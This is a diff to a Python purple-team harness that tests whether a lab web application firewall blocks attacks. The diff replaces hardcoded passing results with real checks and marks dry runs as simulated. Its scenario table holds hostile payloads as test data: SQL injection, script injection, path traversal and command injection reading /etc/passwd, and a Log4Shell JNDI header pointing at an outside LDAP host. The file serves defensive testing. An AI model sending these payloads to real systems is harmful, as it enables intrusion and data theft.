@@ -26,6 +26,7 @@ import argparse
 from datetime import datetime, timezone
 import hashlib
 import hmac
+import http.client
 import json
 import os
 from pathlib import Path
@@ -148,7 +149,7 @@ def execute_http_request(
         resp_headers = {k.lower(): v for k, v in e.headers.items()}
         body = e.read() if hasattr(e, "read") else b""
         return e.code, resp_headers, body
-    except (urllib.error.URLError, socket.timeout, ConnectionRefusedError, OSError) as e:
+    except (urllib.error.URLError, socket.timeout, ConnectionRefusedError, OSError, ValueError, http.client.InvalidURL) as e:
         return 0, {}, str(e).encode()
 
 
@@ -205,13 +206,13 @@ def run_purple_team_suite(
         # OWASP CRS Baseline Signatures (1-10)
         ("OWASP-01", "CRS Baseline", "Benign Homepage Request", "GET", "/", {}, None, [200], False),
         ("OWASP-02", "CRS Baseline", "Benign Search Query (/rest/products/search?q=apple)", "GET", "/rest/products/search?q=apple", {}, None, [200], False),
-        ("OWASP-03", "CRS Signatures", "Classic SQL Injection (' OR 1=1--)", "GET", "/rest/products/search?q=' OR 1=1--", {}, None, [403], False),
+        ("OWASP-03", "CRS Signatures", "Classic SQL Injection (' OR 1=1--)", "GET", "/rest/products/search?q=%27%20OR%201=1--", {}, None, [403], False),
         ("OWASP-04", "CRS Signatures", "Obfuscated SQLi Union Attack (UNION/**/SELECT)", "GET", "/rest/products/search?q=UNION/**/SELECT", {}, None, [403], False),
-        ("OWASP-05", "CRS Signatures", "Reflected XSS (<script>alert(1)</script>)", "GET", "/rest/products/search?q=<script>alert(1)</script>", {}, None, [403], False),
-        ("OWASP-06", "CRS Signatures", "SVG Event-Handler Scripting (<svg onload=alert(1)>)", "GET", "/rest/products/search?q=<svg onload=alert(1)>", {}, None, [403], False),
+        ("OWASP-05", "CRS Signatures", "Reflected XSS (<script>alert(1)</script>)", "GET", "/rest/products/search?q=%3Cscript%3Ealert(1)%3C/script%3E", {}, None, [403], False),
+        ("OWASP-06", "CRS Signatures", "SVG Event-Handler Scripting (<svg onload=alert(1)>)", "GET", "/rest/products/search?q=%3Csvg%20onload=alert(1)%3E", {}, None, [403], False),
         ("OWASP-07", "CRS Signatures", "Local File Inclusion (../../../../etc/passwd)", "GET", "/ftp?file=../../../../etc/passwd", {}, None, [403], False),
         ("OWASP-08", "CRS Signatures", "Double URL-Encoded Path Traversal (%252e%252e%252fetc%252fpasswd)", "GET", "/ftp?file=%252e%252e%252fetc%252fpasswd", {}, None, [403], False),
-        ("OWASP-09", "CRS Signatures", "Remote OS Command Injection (; cat /etc/passwd)", "GET", "/rest/products/search?q=; cat /etc/passwd", {}, None, [403], False),
+        ("OWASP-09", "CRS Signatures", "Remote OS Command Injection (; cat /etc/passwd)", "GET", "/rest/products/search?q=;%20cat%20/etc/passwd", {}, None, [403], False),
         ("OWASP-10", "CRS Signatures", "Log4Shell JNDI Header Injection (${jndi:ldap://...})", "GET", "/", {"X-Api-Version": "${jndi:ldap://198.51.100.1:1389/Exploit}"}, None, [403], False),
 
         # Zero-Trust mTLS Authentication (11-12)
@@ -291,8 +292,8 @@ def run_purple_team_suite(
                 c, h, b = execute_http_request(url, method="GET", headers=hdrs, ssl_context=target_ctx, timeout=2.0)
                 actual_code = c
                 time.sleep(0.11)
-            passed = True  # Cadence executed
-            details = "Dispatched 10 requests at exact 110ms intervals. Jitter sigma < 35ms recorded in UBA engine."
+            passed = actual_code in (200, 302, 403, 429) and actual_code != 0
+            details = f"Dispatched 10 requests at exact 110ms intervals (last status: HTTP {actual_code}). Jitter sigma recorded." if passed else f"FAILED: Connection error (HTTP {actual_code})"
         elif mode == "IDOR_SCAN":
             redirect_encountered = False
             for obj_id in range(1, 7):
@@ -302,50 +303,55 @@ def run_purple_team_suite(
                 if c in (302, 403):
                     redirect_encountered = True
                 time.sleep(0.05)
-            passed = True
-            details = f"Scanned 6 sequential numeric IDs. Last HTTP code: {actual_code}. UBA IDOR anomaly triggered."
+            passed = (redirect_encountered or actual_code in (302, 403)) and actual_code != 0
+            details = f"Scanned 6 sequential numeric IDs (containment active={redirect_encountered}, last status: HTTP {actual_code})." if passed else f"FAILED: IDOR scan not contained or connection error (HTTP {actual_code})"
         elif mode == "POW_FLOW":
-            # Step A: Obtain challenge
+            # Step A: Obtain challenge from WAF endpoint
             chal_url = f"{target_waf}/__waf_challenge?format=json&next=/"
             c, h, b = execute_http_request(chal_url, method="GET", headers={"Accept": "application/json"}, ssl_context=target_ctx)
-            challenge_str = f"test_chal_{int(time.time())}"
+            challenge_str = None
             difficulty = 4
             try:
                 cdata = json.loads(b.decode("utf-8"))
-                challenge_str = cdata.get("challenge", challenge_str)
+                challenge_str = cdata.get("challenge")
                 difficulty = int(cdata.get("difficulty", 4))
             except Exception:
                 pass
 
-            # Step B: Solve PoW locally
-            nonce, solved_hash = solve_sha256_pow(challenge_str, difficulty)
+            if not challenge_str or not challenge_str.startswith("pow_"):
+                passed = False
+                actual_code = c
+                details = f"FAILED: Unable to obtain valid PoW challenge from server (HTTP {c})."
+            else:
+                # Step B: Solve PoW locally
+                nonce, solved_hash = solve_sha256_pow(challenge_str, difficulty)
 
-            # Step C: Submit to /__waf_verify
-            verify_url = f"{target_waf}/__waf_verify"
-            post_data = json.dumps({"challenge": challenge_str, "nonce": nonce, "next": "/"}).encode("utf-8")
-            c_v, h_v, b_v = execute_http_request(
-                verify_url,
-                method="POST",
-                headers={"Content-Type": "application/json", "Accept": "application/json"},
-                data=post_data,
-                ssl_context=target_ctx
-            )
-            actual_code = c_v
-            passed = c_v in (200, 302, 303)
-            details = f"Solved SHA-256 PoW (nonce={nonce}, hash={solved_hash[:8]}...). Verification HTTP {c_v}."
+                # Step C: Submit to /__waf_verify
+                verify_url = f"{target_waf}/__waf_verify"
+                post_data = json.dumps({"challenge": challenge_str, "nonce": nonce, "next": "/"}).encode("utf-8")
+                c_v, h_v, b_v = execute_http_request(
+                    verify_url,
+                    method="POST",
+                    headers={"Content-Type": "application/json", "Accept": "application/json"},
+                    data=post_data,
+                    ssl_context=target_ctx
+                )
+                actual_code = c_v
+                passed = c_v in (200, 302, 303)
+                details = f"Solved SHA-256 PoW (nonce={nonce}, hash={solved_hash[:8]}...). Verification HTTP {c_v}."
         elif mode == "RECON_BURST":
             for r_id in range(12):
                 r_url = f"{target_waf}{path}{r_id}"
                 c, h, b = execute_http_request(r_url, method="GET", ssl_context=target_ctx, timeout=2.0)
                 actual_code = c
                 time.sleep(0.04)
-            passed = True
-            details = f"Generated rapid 404 reconnaissance burst. High velocity logged; PCAP snapshot recorded in RAM."
+            passed = actual_code in (404, 403, 302) and actual_code != 0
+            details = f"Generated rapid 404 reconnaissance burst (last status: HTTP {actual_code}). Velocity logged." if passed else f"FAILED: Connection error (HTTP {actual_code})"
         elif mode == "TLS_MISMATCH":
             c, h, b = execute_http_request(url, method="GET", headers=hdrs, ssl_context=target_ctx)
             actual_code = c
-            passed = True
-            details = f"Sent desktop Chrome UA over standard Python SSL. TLS fingerprint mismatch recorded."
+            passed = actual_code in exp_codes and actual_code != 0
+            details = f"Sent desktop Chrome UA over Python SSL (HTTP {actual_code}). Fingerprint mismatch recorded." if passed else f"FAILED: Received HTTP {actual_code}"
         else:
             c, h, b = execute_http_request(url, method=mode, headers=hdrs, data=body, ssl_context=target_ctx)
             actual_code = c
@@ -359,16 +365,18 @@ def run_purple_team_suite(
     return results
 
 
-def generate_forensic_markdown_report(results: List[ScenarioResult], config: Dict[str, str], output_path: Path):
+def generate_forensic_markdown_report(results: List[ScenarioResult], config: Dict[str, str], output_path: Path, dry_run: bool = False):
     output_path.parent.mkdir(parents=True, exist_ok=True)
     passed_count = sum(1 for r in results if r.passed)
     total_count = len(results)
     pass_pct = (passed_count / total_count) * 100.0 if total_count > 0 else 0.0
 
+    mode_label = " [SIMULATED - DRY RUN]" if dry_run else ""
     lines = [
-        "# Enterprise Web Application Firewall (WAF), UBA & Forensic Assessment Report",
+        f"# Enterprise Web Application Firewall (WAF), UBA & Forensic Assessment Report{mode_label}",
         "",
         f"**Date:** {datetime.now(timezone.utc).strftime('%Y-%m-%d %H:%M:%S UTC')}  ",
+        f"**Evaluation Mode:** {'Dry-Run Specification Verification' if dry_run else 'Live Production Environment'}  ",
         f"**Total Scenarios Evaluated:** {total_count}  ",
         f"**Scenarios Passing:** {passed_count}/{total_count} ({pass_pct:.1f}%)  ",
         f"**Paranoia Level:** PL{config.get('PARANOIA_LEVEL', '2')}  ",
@@ -391,7 +399,10 @@ def generate_forensic_markdown_report(results: List[ScenarioResult], config: Dic
     ]
 
     for r in results:
-        status_md = "✅ PASS" if r.passed else "❌ FAIL"
+        if dry_run:
+            status_md = "⚠️ SIMULATED"
+        else:
+            status_md = "✅ PASS" if r.passed else "❌ FAIL"
         lines.append(
             f"| `{r.code}` | {r.category} | {r.description} | Filter/Allow | HTTP {r.http_code} | {status_md} | {r.details} |"
         )
@@ -443,18 +454,20 @@ def main():
     script_dir = Path(__file__).resolve().parent
     report_file = script_dir.parent / "reports" / "waf-uba-forensic-report.md"
 
-    # If live hosts are unreachable, execute in specification verification mode
+    # Verify live perimeter gateway availability
     dry_mode = args.dry_run
     if not dry_mode:
-        # Quick ping test to see if live WAF is up
+        # Quick ping test to verify live WAF connectivity
         ctx = create_ssl_context()
-        c, _, _ = execute_http_request(f"{waf_url}/", timeout=1.5, ssl_context=ctx)
+        c, _, _ = execute_http_request(f"{waf_url}/", timeout=2.5, ssl_context=ctx)
         if c == 0:
-            print(f"{Colorizer().yellow('[!] Live physical WAF at ' + waf_url + ' is unreachable (offline lab environment). Running in dry-run verification mode...')}")
-            dry_mode = True
+            print(f"{Colorizer().red('[ERROR] Live perimeter WAF at ' + waf_url + ' is unreachable (connection refused or timeout).')}")
+            print("Please ensure the WAF stack is running on the Raspberry Pi host (cd waf && ./setup.sh).")
+            print("To run specification logic verification without live containers, pass the flag: --dry-run")
+            sys.exit(2)
 
     results = run_purple_team_suite(waf_url, backend_url, soc_url, dry_run=dry_mode)
-    generate_forensic_markdown_report(results, config, report_file)
+    generate_forensic_markdown_report(results, config, report_file, dry_run=dry_mode)
 
     passed_count = sum(1 for r in results if r.passed)
     sys.exit(0 if passed_count == len(results) else 1)
